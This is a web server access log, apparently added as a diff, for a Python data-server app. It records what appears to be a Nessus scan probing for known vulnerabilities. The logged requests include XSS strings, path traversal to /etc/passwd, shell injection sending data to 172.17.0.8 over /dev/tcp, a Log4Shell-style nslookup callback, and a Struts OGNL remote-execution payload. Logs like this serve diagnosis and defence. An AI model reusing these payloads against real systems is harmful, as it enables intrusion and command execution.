+2026-12-14 18:11:05,341 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:05,448 INFO 10.96.24.24 - "GET /<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:05,538 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:05,542 INFO 10.96.24.24 - "GET <meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:05,544 INFO 10.96.24.24 - "GET /cgi-bin/agorn.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:05,736 INFO 10.96.24.24 - "GET /?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 200 -
+2026-12-14 18:11:05,945 INFO 10.96.24.24 - "GET /kylin/api/admin/version HTTP/1.1" 404 -
+2026-12-14 18:11:06,538 INFO 10.96.24.24 - "GET /translations/en.json HTTP/1.1" 404 -
+2026-12-14 18:11:06,744 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:07,053 INFO 10.96.24.24 - "GET /unified-console.html HTTP/1.1" 404 -
+2026-12-14 18:11:07,438 INFO 10.96.24.24 - "GET /login/ HTTP/1.1" 404 -
+2026-12-14 18:11:07,836 INFO 10.96.24.24 - "GET /admin/airflow/login HTTP/1.1" 404 -
+2026-12-14 18:11:07,844 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:08,246 INFO 10.96.24.24 - "GET /api/v1/?format=api HTTP/1.1" 404 -
+2026-12-14 18:11:08,739 INFO 10.96.24.24 - "GET /api/v1/?format=api HTTP/1.1" 404 -
+2026-12-14 18:11:08,949 INFO 10.96.24.24 - "GET /#login HTTP/1.1" 200 -
+2026-12-14 18:11:09,551 INFO 10.96.24.24 - "GET /libs/granite/core/content/login.html HTTP/1.1" 404 -
+2026-12-14 18:11:09,848 INFO 10.96.24.24 - "GET /system/login HTTP/1.1" 404 -
+2026-12-14 18:11:10,149 INFO 10.96.24.24 - "GET /system/login HTTP/1.1" 404 -
+2026-12-14 18:11:10,440 INFO 10.96.24.24 - "GET /courier/web/1000@/wmLogin.html HTTP/1.1" 404 -
+2026-12-14 18:11:10,848 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:10,935 INFO 10.96.24.24 - "GET /cgi-bin/bugreport.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:10,939 INFO 10.96.24.24 - "GET usaherds/Logon.aspx HTTP/1.1" 404 -
+2026-12-14 18:11:11,236 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:11,336 INFO 10.96.24.24 - "GET /servlet/admin?category=server&method=listAll&Authorization=Digest+username%3D%22admin%22%2C+response%3D%22ae9f86d6beaa3f9ecb9a5b7e072a4138%22%2C+nonce%3D%222b089ba7985a883ab2eddcd3539a6c94%22%2C+realm%3D%22adminRealm%22%2C+uri%3D%22%2Fservlet%2Fadmin%22&service= HTTP/1.0" 404 -
+2026-12-14 18:11:11,850 INFO 10.96.24.24 - "GET /chassis/config/GeneralChassisConfig.html HTTP/1.1" 404 -
+2026-12-14 18:11:12,149 INFO 10.96.24.24 - "GET /this_page_should_not_exist.htm HTTP/1.1" 404 -
+2026-12-14 18:11:12,738 INFO 10.96.24.24 - "GET /qwe/qwe/index.html HTTP/1.1" 404 -
+2026-12-14 18:11:15,648 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:16,255 INFO 10.96.24.24 - "GET /cgi-bin/cart.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:21,641 INFO 10.96.24.24 - "GET /cgi-bin/clwarn.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:26,843 INFO 10.96.24.24 - "GET /cgi-bin/count.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:32,348 INFO 10.96.24.24 - "GET /cgi-bin/Count.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:37,837 INFO 10.96.24.24 - "GET /cgi-bin/faqmanager.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:43,140 INFO 10.96.24.24 - "GET /cgi-bin/FormHandler.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:45,247 INFO 10.96.24.24 - "GET /webhost HTTP/1.1" 404 -
+2026-12-14 18:11:45,247 INFO 10.96.24.24 - "GET /Websense/cgi-bin/WsCgiLogin.exe?Page=login&UserName=nessus%22%3e%3cscript%3ealert%28%27websense_username_xss.nasl%27%29%3c%2fscript%3e HTTP/1.1" 404 -
+2026-12-14 18:11:45,348 INFO 10.96.24.24 - "GET /console/faces/com_sun_web_ui/help/masthead.jsp?windowTitle=%3c/title%3e%3cscript%3ealert(%27sun_java_web_console_helpwindow_xss.nasl%27)%3c/script%3e HTTP/1.1" 404 -
+2026-12-14 18:11:45,636 INFO 10.96.24.24 - "GET /?"><script>alert('struts_sa_surl_xss.nasl-1797289905')</script> HTTP/1.1" 200 -
+2026-12-14 18:11:45,640 INFO 10.96.24.24 - "GET /LoginPage.do HTTP/1.1" 404 -
+2026-12-14 18:11:45,641 INFO 10.96.24.24 - "GET /console/faces/com_sun_web_ui/help/helpwindow.jsp?windowTitle=%3c/title%3e%3cscript%3ealert(%27sun_java_web_console_helpwindow_xss.nasl%27)%3c/script%3e HTTP/1.1" 404 -
+2026-12-14 18:11:45,745 INFO 10.96.24.24 - "GET /home.jsf?autoScroll=0%2c275%29%3b%2f%2f--%3e%3c%2fscript%3e%3cscript%3ealert%28%27myfaces_tomahawk_autoscroll_xss.nasl%27 HTTP/1.1" 404 -
+2026-12-14 18:11:45,836 INFO 10.96.24.24 - "GET /index.aspx HTTP/1.1" 404 -
+2026-12-14 18:11:46,147 INFO 10.96.24.24 - "GET /Default.aspx HTTP/1.1" 404 -
+2026-12-14 18:11:46,149 INFO 10.96.24.24 - "GET /login?user=**%3Cscript%3EJavaScript:alert('cpanel_login_user_xss.nasl')%3B%3C%2Fscript%3E HTTP/1.1" 404 -
+2026-12-14 18:11:46,150 INFO 10.96.24.24 - "GET /item.fts?href=%22%3E%3Cscript%3Ealert%28%22ftgate_44002.nasl%22%29%3C%2Fscript%3E%3B HTTP/1.1" 404 -
+2026-12-14 18:11:46,336 INFO 10.96.24.24 - "GET /admin/statistics/ConfigureStatistics HTTP/1.1" 404 -
+2026-12-14 18:11:46,551 INFO 10.96.24.24 - "GET /altercast/AlterCast?op=%3cscript%3ealert%28%22adobe_document_server_61.nasl%22%29%3c%2fscript%3e HTTP/1.1" 404 -
+2026-12-14 18:11:46,641 INFO 10.96.24.24 - "GET /nul.dbm HTTP/1.1" 404 -
+2026-12-14 18:11:47,136 INFO 10.96.24.24 - "GET /s/cfx/_/;/WEB-INF/web.xml HTTP/1.1" 404 -
+2026-12-14 18:11:47,551 INFO 10.96.24.24 - "GET /s/cfx/_/;/WEB-INF/classes/seraph-config.xml HTTP/1.1" 404 -
+2026-12-14 18:11:48,145 INFO 10.96.24.24 - "GET /getfile?key=/dummy.file HTTP/1.1" 404 -
+2026-12-14 18:11:48,238 INFO 10.96.24.24 - "GET /s/cfx/_/;/WEB-INF/decorators.xml HTTP/1.1" 404 -
+2026-12-14 18:11:48,342 INFO 10.96.24.24 - "GET /mxhelp/cgi-bin/namazucgi?lang=/../../../../../../../../../../../../../boot.ini HTTP/1.1" 404 -
+2026-12-14 18:11:48,549 INFO 10.96.24.24 - "GET /cgi-bin/FormMail.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:48,842 INFO 10.96.24.24 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.properties HTTP/1.1" 404 -
+2026-12-14 18:11:49,036 INFO 10.96.24.24 - "GET /index.jsp HTTP/1.1" 404 -
+2026-12-14 18:11:49,037 INFO 10.96.24.24 - "GET /web.config HTTP/1.1" 404 -
+2026-12-14 18:11:49,041 INFO 10.96.24.24 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.xml HTTP/1.1" 404 -
+2026-12-14 18:11:49,052 INFO 10.96.24.24 - "GET /index.jsp HTTP/1.1" 404 -
+2026-12-14 18:11:49,053 INFO 10.96.24.24 - "GET /scripts/w3who.dll HTTP/1.1" 404 -
+2026-12-14 18:11:49,144 INFO 10.96.24.24 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml HTTP/1.1" 404 -
+2026-12-14 18:11:49,235 INFO 10.96.24.24 - "GET /cgi-bin/filescan HTTP/1.1" 404 -
+2026-12-14 18:11:49,448 INFO 10.96.24.24 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.properties HTTP/1.1" 404 -
+2026-12-14 18:11:49,545 INFO 10.96.24.24 - "GET /struts/webconsole.html HTTP/1.1" 404 -
+2026-12-14 18:11:49,636 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:49,738 INFO 10.96.24.24 - "POST / HTTP/1.1" 404 -
+2026-12-14 18:11:49,739 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:49,936 INFO 10.96.24.24 - "GET //${1673075317+5}.action HTTP/1.1" 404 -
+2026-12-14 18:11:50,035 INFO 10.96.24.24 - "GET //struts/webconsole.html HTTP/1.1" 404 -
+2026-12-14 18:11:50,440 INFO 10.96.24.24 - code 400, message Bad request syntax ('\x16\x03\x01\x00£\x01\x00\x00\x9f\x03\x01`$Þ°\x98n\x97êÀRJø+*¡\x8f~V¥\x14²\x87ÛÄ5¢³ê\x8ftu\x05\x00\x00RÀ')
+2026-12-14 18:11:50,440 INFO 10.96.24.24 - " £  `$Þ°nêÀRJø+*¡~V¥²ÛÄ5¢³êtu  RÀ" 400 -
+2026-12-14 18:11:50,739 INFO 10.96.24.24 - "GET /.anydomain.test HTTP/1.0" 404 -
+2026-12-14 18:11:50,751 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:50,848 INFO 10.96.24.24 - "GET /etc/mnt_info.csv HTTP/1.1" 404 -
+2026-12-14 18:11:50,939 INFO 10.96.24.24 - "POST /javax.faces.resource/dynamiccontent.properties.xhtml HTTP/1.1" 404 -
+2026-12-14 18:11:51,141 INFO 10.96.24.24 - "GET /.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:51,336 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:51,339 INFO 10.96.24.24 - "GET /xsql/demo/airport/airport.xsql?xml-stylesheet=none HTTP/1.1" 404 -
+2026-12-14 18:11:51,344 INFO 10.96.24.24 - "GET /jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:51,549 INFO 10.96.24.24 - "POST /OA_HTML/configurator/UiServlet HTTP/1.1" 404 -
+2026-12-14 18:11:51,550 INFO 10.96.24.24 - "GET /OvCgi/freeIPaddrs.ovpl?netnum=127.0.0.1&netmask=255.255.255.0&netid=127.0.0.1%20|%20id| HTTP/1.1" 404 -
+2026-12-14 18:11:51,642 INFO 10.96.24.24 - "GET /.well-known/jwks HTTP/1.1" 404 -
+2026-12-14 18:11:51,743 INFO 10.96.24.24 - "GET /setup/setup-/../../log.jsp?log=info&mode=asc&lines=10 HTTP/1.1" 404 -
+2026-12-14 18:11:51,747 INFO 10.96.24.24 - "GET /api/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:51,842 INFO 10.96.24.24 - "GET /lcgi/sewse.nlm?sys:/novonyx/suitespot/docs/sewse/viewcode.jse+httplist+httplist/../../../../../system/autoexec.ncf HTTP/1.1" 404 -
+2026-12-14 18:11:51,844 INFO 10.96.24.24 - "GET /auth/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:52,236 INFO 10.96.24.24 - "GET /api/getServices?name[]=$(/bin/bash%20-c%20%22nslookup%20log4shell-generic-YXXcfgc5Y7SkyGs0mm3tten.w.nessus.org) HTTP/1.1" 404 -
+2026-12-14 18:11:52,346 INFO 10.96.24.24 - "GET /oauth/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:52,441 INFO 10.96.24.24 - "GET /oauth2/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:52,539 INFO 10.96.24.24 - "GET /.well-known/oauth/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:52,545 INFO 10.96.24.24 - "GET /v1/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-14 18:11:53,039 INFO 10.96.24.24 - "GET /././.. HTTP/1.1" 404 -
+2026-12-14 18:11:53,046 INFO 10.96.24.24 - "GET ././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././../../../../../../../../ HTTP/1.1" 404 -
+2026-12-14 18:11:53,436 INFO 10.96.24.24 - "GET /version HTTP/1.1" 404 -
+2026-12-14 18:11:53,544 INFO 10.96.24.24 - "GET /.%252e/.%252e/.%252e/.%252e/windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:11:53,640 INFO 10.96.24.24 - "GET /.%252e/.%252e/.%252e/.%252e/winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:11:53,741 INFO 10.96.24.24 - "GET /.%252e/.%252e/.%252e/.%252e/.%252e/.%252e/.%252e/etc/passwd HTTP/1.1" 404 -
+2026-12-14 18:11:54,242 INFO 10.96.24.24 - "GET /cgi-bin/guestbook.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:54,449 INFO 10.96.24.24 - "GET /search?NS-query-pat=..\..\..\..\..\..\..\..\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:11:54,642 INFO 10.96.24.24 - "GET /search?NS-query-pat=../../../../../../../../../etc/passwd HTTP/1.1" 404 -
+2026-12-14 18:11:54,940 INFO 10.96.24.24 - "GET /ifx/?LO=../../../../../etc/passwd HTTP/1.1" 404 -
+2026-12-14 18:11:55,238 INFO 10.96.24.24 - "GET /status.xsl. HTTP/1.1" 404 -
+2026-12-14 18:11:55,335 INFO 10.96.24.24 - "POST /vendor/htmlawed/htmlawed/htmLawedTest.php HTTP/1.1" 404 -
+2026-12-14 18:11:55,341 INFO 10.96.24.24 - "POST /glpi/vendor/htmlawed/htmlawed/htmLawedTest.php HTTP/1.1" 404 -
+2026-12-14 18:11:55,351 INFO 10.96.24.24 - "GET /v650kxxYrG1v HTTP/1.1" 404 -
+2026-12-14 18:11:55,454 INFO 10.96.24.24 - code 501, message Unsupported method ('PUT')
+2026-12-14 18:11:55,454 INFO 10.96.24.24 - "PUT /v650kxxYrG1v HTTP/1.1" 501 -
+2026-12-14 18:11:55,539 INFO 10.96.24.24 - "GET /v650kxxYrG1v HTTP/1.1" 404 -
+2026-12-14 18:11:57,041 INFO 10.96.24.24 - "GET /remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession HTTP/1.1" 404 -
+2026-12-14 18:11:57,148 INFO 10.96.24.24 - "POST /FormHandler.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:57,446 INFO 10.96.24.24 - "GET /cgi-bin/faqmanager.cgi?toc=/etc/passwd%00 HTTP/1.1" 404 -
+2026-12-14 18:11:57,540 INFO 10.96.24.24 - "GET /api/getServices?name[]=$(bash%20-c%20%22echo%20exploited_port[8765]by_nessus%20%3E/dev/tcp/172.17.0.8/32819") HTTP/1.1" 404 -
+2026-12-14 18:11:57,551 INFO 10.96.24.24 - "POST http://127.0.0.1/iControl/iControlPortal.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:58,047 INFO 10.96.24.24 - "GET /WebInterface/ HTTP/1.1" 404 -
+2026-12-14 18:11:58,048 INFO 10.96.24.24 - "GET /DB4Web/29813109f908:23/foo HTTP/1.1" 404 -
+2026-12-14 18:11:58,246 INFO 10.96.24.24 - "GET /CFIDE/administrator/index.cfm HTTP/1.1" 404 -
+2026-12-14 18:11:58,247 INFO 10.96.24.24 - "GET /WebInterface HTTP/1.1" 404 -
+2026-12-14 18:11:58,539 INFO 10.96.24.24 - "GET /backend/settings/oauth_adfs?hostname=10.64.199.11 HTTP/1.1" 404 -
+2026-12-14 18:11:58,541 INFO 10.96.24.24 - "GET /cwhp/XmpFileDownloadServlet?parameterName=downloadDoc&downloadDirectory=..\..\..\Windows\System32\drivers\etc\&readmeText=1 HTTP/1.1" 404 -
+2026-12-14 18:11:58,836 INFO 10.96.24.24 - "GET /dev/ HTTP/1.1" 404 -
+2026-12-14 18:11:58,940 INFO 10.96.24.24 - "GET /gui/ HTTP/1.1" 404 -
+2026-12-14 18:11:59,048 INFO 10.96.24.24 - "GET /gui/ HTTP/1.1" 404 -
+2026-12-14 18:11:59,280 INFO 10.96.24.24 - "GET /axis/DirectDownload.jsp HTTP/1.1" 404 -
+2026-12-14 18:11:59,281 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:59,344 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:59,540 INFO 10.96.24.24 - "POST /cgi-bin/file_transfer.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:59,844 INFO 10.96.24.24 - "GET /cgi-bin/help.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:59,945 INFO 10.96.24.24 - "GET /logon?onok=%22%3e%3cscript%3ealert%28%27axon_logon_xss.nasl%27%29%3c%2fscript%3e HTTP/1.1" 404 -
+2026-12-14 18:12:00,139 INFO 10.96.24.24 - "GET /error_page.htm HTTP/1.1" 404 -
+2026-12-14 18:12:00,146 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:12:00,447 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('¬í\x00\x05sr\x00>org.apache.logging.log4j.core.impl.Log4jLogEvent$LogEventProxy\x88-\x9a\x7f²^Ãý\x03\x00\x11Z\x00')
+2026-12-14 18:12:00,448 INFO 10.96.24.24 - "¬í sr >org.apache.logging.log4j.core.impl.Log4jLogEvent$LogEventProxy-²^Ãý Z isEndOfBatchZ isLocationRequiredI nanoOfMillisecondJ threadIdI threadPriorityJ " 400 -
+2026-12-14 18:12:00,545 INFO 10.96.24.24 - "GET /note.txt?F_notini=&T_note=&nomentreprise=blah&filenote=../../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:12:00,636 INFO 10.96.24.24 - "GET /note.txt?F_notini=&T_note=&nomentreprise=blah&filenote=../../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:12:00,736 INFO 10.96.24.24 - "GET /SiteScope/cgi/go.exe/SiteScope?page=eventLog&machine=&logName=System&account=administrator HTTP/1.1" 404 -
+2026-12-14 18:12:00,838 INFO 10.96.24.24 - "GET /..\pixfir~1\how_to_login.html HTTP/1.1" 404 -
+2026-12-14 18:12:00,936 INFO 10.96.24.24 - "GET /trace.axd HTTP/1.1" 404 -
+2026-12-14 18:12:00,945 INFO 10.96.24.24 - "GET /global.asa HTTP/1.1" 404 -
+2026-12-14 18:12:01,038 WARNING 400 GET /index.jsp%00x: embedded null byte
+2026-12-14 18:12:01,038 INFO 10.96.24.24 - "GET /index.jsp%00x HTTP/1.1" 400 -
+2026-12-14 18:12:01,049 INFO 10.96.24.24 - "GET /user_settings.cfg HTTP/1.1" 404 -
+2026-12-14 18:12:05,139 INFO 10.96.24.24 - "GET /cgi-bin/hi HTTP/1.1" 404 -
+2026-12-14 18:12:05,638 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('¬í\x00\x05sr\x00>org.apache.logging.log4j.core.impl.Log4jLogEvent$LogEventProxy\x88-\x9a\x7f²^Ãý\x03\x00\x11Z\x00')
+2026-12-14 18:12:05,638 INFO 10.96.24.24 - "¬í sr >org.apache.logging.log4j.core.impl.Log4jLogEvent$LogEventProxy-²^Ãý Z isEndOfBatchZ isLocationRequiredI nanoOfMillisecondJ threadIdI threadPriorityJ " 400 -
+2026-12-14 18:12:10,438 INFO 10.96.24.24 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-14 18:12:11,344 INFO 10.96.24.24 - "GET /password HTTP/1.1" 404 -
+2026-12-14 18:12:13,350 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 414, in handle_one_request
+    if not self.parse_request():
+           ^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/http/server.py", line 346, in parse_request
+    self.headers = http.client.parse_headers(self.rfile,
+                   ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/http/client.py", line 253, in parse_headers
+    headers = _read_headers(fp)
+              ^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/http/client.py", line 226, in _read_headers
+    line = fp.readline(_MAXLINE + 1)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-14 18:12:15,652 INFO 10.96.24.24 - "GET /cgi-bin/index.pl HTTP/1.1" 404 -
+2026-12-14 18:12:21,236 INFO 10.96.24.24 - "GET /cgi-bin/index.sh HTTP/1.1" 404 -
+2026-12-14 18:12:26,943 INFO 10.96.24.24 - "GET /cgi-bin/login.cgi HTTP/1.1" 404 -
+2026-12-14 18:12:32,641 INFO 10.96.24.24 - "GET /cgi-bin/mailit.pl HTTP/1.1" 404 -
+2026-12-14 18:12:38,338 INFO 10.96.24.24 - "GET /cgi-bin/mt/mt-check.cgi HTTP/1.1" 404 -
+2026-12-14 18:12:43,850 INFO 10.96.24.24 - "GET /cgi-bin/mt/mt-load.cgi HTTP/1.1" 404 -
+2026-12-14 18:12:49,637 INFO 10.96.24.24 - "GET /cgi-bin/mt-static/mt-check.cgi HTTP/1.1" 404 -
+2026-12-14 18:12:55,448 INFO 10.96.24.24 - "GET /cgi-bin/mt-static/mt-load.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:01,149 INFO 10.96.24.24 - "GET /cgi-bin/ncbook/book.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:06,948 INFO 10.96.24.24 - "GET /cgi-bin/printenv HTTP/1.1" 404 -
+2026-12-14 18:13:12,943 INFO 10.96.24.24 - "GET /cgi-bin/printenv.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:18,836 INFO 10.96.24.24 - "GET /cgi-bin/quickstore.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:25,044 INFO 10.96.24.24 - "GET /cgi-bin/search HTTP/1.1" 404 -
+2026-12-14 18:13:31,435 INFO 10.96.24.24 - "GET /cgi-bin/search.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:37,338 INFO 10.96.24.24 - "GET /cgi-bin/search/search.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:42,742 INFO 10.96.24.24 - "GET /cgi-bin/status HTTP/1.1" 404 -
+2026-12-14 18:13:47,945 INFO 10.96.24.24 - "GET /cgi-bin/status.cgi HTTP/1.1" 404 -
+2026-12-14 18:13:58,043 INFO 10.96.24.24 - "GET /cgi-bin/test.cgi HTTP/1.1" 404 -
+2026-12-14 18:14:03,836 INFO 10.96.24.24 - "GET /cgi-bin/test.sh HTTP/1.1" 404 -
+2026-12-14 18:14:09,437 INFO 10.96.24.24 - "GET /cgi-bin/test-cgi HTTP/1.1" 404 -
+2026-12-14 18:14:15,344 INFO 10.96.24.24 - "GET /cgi-bin/upload.cgi HTTP/1.1" 404 -
+2026-12-14 18:14:21,736 INFO 10.96.24.24 - "GET /cgi-bin/urlcount.cgi HTTP/1.1" 404 -
+2026-12-14 18:14:27,736 INFO 10.96.24.24 - "GET /cgi-bin/viewcvs.cgi HTTP/1.1" 404 -
+2026-12-14 18:14:34,136 INFO 10.96.24.24 - "GET /cgi-bin/wa HTTP/1.1" 404 -
+2026-12-14 18:14:40,536 INFO 10.96.24.24 - "GET /cgi-bin/wa.cgi HTTP/1.1" 404 -
+2026-12-14 18:14:46,736 INFO 10.96.24.24 - "GET /cgi-bin/wa.exe HTTP/1.1" 404 -
+2026-12-14 18:14:52,552 INFO 10.96.24.24 - "GET /cgi-bin/whois.cgi HTTP/1.1" 404 -
+2026-12-14 18:14:59,090 INFO 10.96.24.24 - "GET /cgi-bin-sdb/printenv HTTP/1.1" 404 -
+2026-12-14 18:15:05,054 INFO 10.96.24.24 - "GET /cgi-mod/index.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:11,336 INFO 10.96.24.24 - "GET /cgi-sys/defaultwebpage.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:17,244 INFO 10.96.24.24 - "GET /cgi-sys/entropysearch.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:23,233 INFO 10.96.24.24 - "GET /index.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:29,246 INFO 10.96.24.24 - "GET /index.pl HTTP/1.1" 404 -
+2026-12-14 18:15:35,037 INFO 10.96.24.24 - "GET /index.sh HTTP/1.1" 404 -
+2026-12-14 18:15:40,650 INFO 10.96.24.24 - "GET /nph-mr.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:46,386 INFO 10.96.24.24 - "GET /query.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:53,260 INFO 10.96.24.24 - "GET /session_login.cgi HTTP/1.1" 404 -
+2026-12-14 18:15:59,434 INFO 10.96.24.24 - "GET /show_bug.cgi HTTP/1.1" 404 -
+2026-12-14 18:16:05,354 INFO 10.96.24.24 - "GET /test HTTP/1.1" 404 -
+2026-12-14 18:16:11,739 INFO 10.96.24.24 - "GET /test.cgi HTTP/1.1" 404 -
+2026-12-14 18:16:18,035 INFO 10.96.24.24 - "GET /ucsm/isSamInstalled.cgi HTTP/1.1" 404 -
+2026-12-14 18:16:24,054 INFO 10.96.24.24 - "GET /whois.cgi HTTP/1.1" 404 -
+2026-12-14 18:16:29,858 INFO 10.96.24.24 - "GET /wp-login.php HTTP/1.1" 404 -
+2026-12-14 18:16:35,449 INFO 10.96.24.24 - "GET /wwwadmin.cgi HTTP/1.1" 404 -
+2026-12-14 18:16:41,140 INFO 10.96.24.24 - "GET /wwwboard.cgi HTTP/1.1" 404 -
+2026-12-14 18:16:46,848 INFO 10.96.24.24 - "GET /xampp/cgi.cgi HTTP/1.1" 404 -
+2026-12-14 18:45:02,358 INFO 10.96.24.24 - "GET /axis2/services/CUPMService/ping HTTP/1.1" 404 -
+2026-12-14 18:45:02,444 INFO 10.96.24.24 - "GET /dfcweb/lib/cupm/nls/applicationproperties.js HTTP/1.1" 404 -
+2026-12-14 18:45:02,555 INFO 10.96.24.24 - "GET /emsam/index.html HTTP/1.1" 404 -
+2026-12-14 18:45:19,345 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:45:47,978 ERROR 500 GET %24%7B%28%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS%29.%28%23ct%3D%23request%5B%27struts.valueStack%27%5D.context%29.%28%23cr%3D%23ct%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D%29.%28%23ou%3D%23cr.getInstance%28%40com.opensymphony.xwork2.ognl.OgnlUtil%40class%29%29.%28%23ou.getExcludedPackageNames%28%29.clear%28%29%29.%28%23ou.getExcludedClasses%28%29.clear%28%29%29.%28%23ct.setMemberAccess%28%23dm%29%29.%28%23cmd%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%27ping%20-c%203%20-p%204749645f6c704c566331%20172.17.0.8%27%29%29%7D//:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 227, in do_GET
+    return self._static(u.path)
+           ^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 237, in _static
+    if store.root not in f.parents or not f.is_file() or f.suffix.lower() not in STATIC_OK:
+                                          ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 894, in is_file
+    return S_ISREG(self.stat().st_mode)
+                   ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 842, in stat
+    return os.stat(self, follow_symlinks=follow_symlinks)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+OSError: [Errno 36] File name too long: "/mnt/ceph_drive/processed/${(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#ct=#request['struts.valueStack'].context).(#cr=#ct['com.opensymphony.xwork2.ActionContext.container']).(#ou=#cr.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ou.getExcludedPackageNames().clear()).(#ou.getExcludedClasses().clear()).(#ct.setMemberAccess(#dm)).(#cmd=@java.lang.Runtime@getRuntime().exec('ping -c 3 -p 4749645f6c704c566331 172.17.0.8'))}"
+
